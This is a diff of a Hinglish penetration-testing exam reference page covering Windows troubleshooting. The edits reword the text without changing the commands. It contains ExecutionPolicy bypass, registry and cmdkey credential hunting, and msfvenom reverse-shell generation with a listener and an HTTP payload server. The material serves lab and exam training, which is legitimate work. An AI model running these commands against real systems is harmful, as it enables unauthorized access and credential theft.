+<p><strong>Pehle ye tay karo ki problem kis type ki hai:</strong> execution policy, Constrained Language/AppLocker/WDAC, AMSI/Defender detection, galat architecture, filesystem ACL, interpreter na milna, transfer fail hona, ya bas command hi galat thi. Error ka exact text note kar lo.</p>
 </details>
 <details id="ref-16-2-amsi-bypass">
 <summary>🧰 16.2 Sabse Chhota Fallback Path</summary>
-<pre class="ref-code"><code class="language-powershell"># ExecutionPolicy Defender/AMSI jaisi cheez nahi hai. Pehle se transfer ki script ke liye:
+<pre class="ref-code"><code class="language-powershell"># ExecutionPolicy, Defender/AMSI jaisi cheez nahi hai. Jo script pehle se transfer kar chuke ho, uske liye:
 powershell.exe -NoProfile -ExecutionPolicy Bypass -File .\script.ps1
 
-# Native ya manual fallbacks
+# Native ya manual dusra raasta
 whoami /all
 sc query
-# Scoped: ek baar me EK task/service query karo — poora verbose dump screen
-# bhar deta hai aur minutes leta hai. Dump 60 s se aage jaye to Ctrl-C karke scope karo.
+# Ek baar me sirf ek task ya service query karo — poora verbose dump screen
+# bhar dega aur minutes lega. Dump 60 second se zyada chale to Ctrl-C dabao aur query chhoti karo.
 schtasks /query /tn &lt;task-name-from-a-listing&gt; /fo LIST /v
 cmdkey /list
 netstat -ano
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
 reg query "HKLM\SYSTEM\CurrentControlSet\Services\&lt;service-name-from-sc-query&gt;" /v ImagePath
 
-# Architecture confirm karo (WMIC naye Windows par deprecated/absent hai — use mat karo):
+# Architecture pakka karo (WMIC naye Windows par purana ho gaya hai ya hai hi nahi — use mat karo):
 Get-CimInstance Win32_OperatingSystem | Select-Object OSArchitecture
 $env:PROCESSOR_ARCHITECTURE</code></pre>
-<p><strong>Preference ka order:</strong> native/manual check → pehle se maujood alternate interpreter/client → architecture-correct binary → sirf tab ek narrowly justified, reversible state change. Kisi bhi mutation ke liye original state aur wajah record karo.</p>
+<p><strong>Pehle ye order rakho:</strong> native ya manual check → pehle se maujood dusra interpreter/client → sahi architecture wali binary → tab jaakar ek chhota, justified aur wapas liya ja sakne wala change. Jo bhi badlo, pehle ki state aur wajah likh lo.</p>
 </details>
 <details id="ref-16-3-payload-obfuscation-techniques">
-<summary>🧪 16.3 Payload / Shell Troubleshooting Bina “Evasion Roulette” Ke</summary>
-<pre class="ref-code"><code class="language-bash"># Pehle boring failure modes verify karo ($LHOST/$LPORT/$TARGET §14.0 me defined hain)
+<summary>🧪 16.3 Payload / Shell Fail Ho To Kya Check Karo — “Evasion Roulette” Mat Khelo</summary>
+<pre class="ref-code"><code class="language-bash"># Pehle aam si galtiyan check karo ($LHOST/$LPORT/$TARGET §14.0 me defined hain)
 file payload.exe
 sha256sum payload.exe
 python3 -m http.server 8000 --bind "$LHOST" --directory .
 ss -lntp | grep ":$LPORT"
 ip route get $TARGET
 
-# Preferred general Windows command-shell payload; x64-specific sirf tab jab zaroori ho.
+# Aam taur par Windows command-shell payload rakho; x64 wala sirf tab jab zaroori ho.
 msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o shell.exe
-# Listener ke bina payload kahin nahi jata — delivery se PEHLE handler start karo:
+# Listener na ho to payload kahin nahi jayega — bhejne se pehle handler start karo:
 #   msfconsole -x "use exploit/multi/handler; set payload windows/shell_reverse_tcp; set LHOST $LHOST; set LPORT $LPORT; run"
 #   (ya: nc -lvnp $LPORT)
-# Payload deliver karne se pehle verify karo handler listening hai:
+# Payload bhejne se pehle check karo ki handler sun raha hai:
 ss -lntp | grep ":$LPORT" || echo "NO HANDLER LISTENING — do not deliver shell.exe yet"</code></pre>
-<p>Agar payload remove ya block ho jaye, to exact symptom note karo aur delivery/execution primitive par dobara socho. Repacking, encoder chains, memory patches aur bade paimane par security controls disable karna — ye exam-time debugging ki kharab default strategies hain.</p>
+<p>Agar payload delete ya block ho jaye, to exact symptom note karo aur socho ki delivery ya execution ka tareeka hi galat to nahi. Baar-baar repack karna, encoder chain lagana, memory patch karna ya bade level par security controls band karna — exam me ye sab pehle try karna galat raasta hai.</p>
 </details>
 <details id="ref-16-4-constrained-language-mode-bypass">
-<summary>🔒 16.4 Constrained PowerShell — Pehle Prove Karo, Phir Tools Badlo</summary>
+<summary>🔒 16.4 Constrained PowerShell — Pehle Pakka Karo, Phir Tool Badlo</summary>
 <pre class="ref-code"><code class="language-powershell">$ExecutionContext.SessionState.LanguageMode
 Get-ExecutionPolicy -List
 Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections   # admin chahiye — error aaye to skip karo aur iske badle whoami /priv + $ExecutionContext.SessionState.LanguageMode use karo
@@ -677,11 +677,11 @@ whoami /groups
 net user
 net localgroup administrators
 sc qc &lt;SERVICE&gt;
-# Scoped: poori-hive recursive searches minutes leti hain aur screen bhar deti hain.
-# Pehle ek named task/key query karo; search 60 s se aage jaye to Ctrl-C karke scope karo.
+# Poori hive me recursive search minutes legi aur screen bhar degi.
+# Pehle ek naam wala task ya key query karo; search 60 second se zyada chale to Ctrl-C dabao aur search chhoti karo.
 schtasks /query /tn &lt;task-name-from-a-listing&gt; /fo LIST /v
 reg query HKCU\SOFTWARE /f password /t REG_SZ /s
 reg query HKLM\SOFTWARE /f password /t REG_SZ /s</code></pre>
-<p>Ye mat maano ki “PowerShell fail hua” ka matlab hai “AMSI bypass dhoondho.” Pehle ye decide karo ki tumhe PowerShell chahiye bhi ya nahi.</p>
+<p>Ye mat samjho ki “PowerShell fail hua” matlab “AMSI bypass dhoondho”. Pehle ye socho ki tumhe PowerShell chahiye bhi ya nahi.</p>
 </details>
 <hr/>
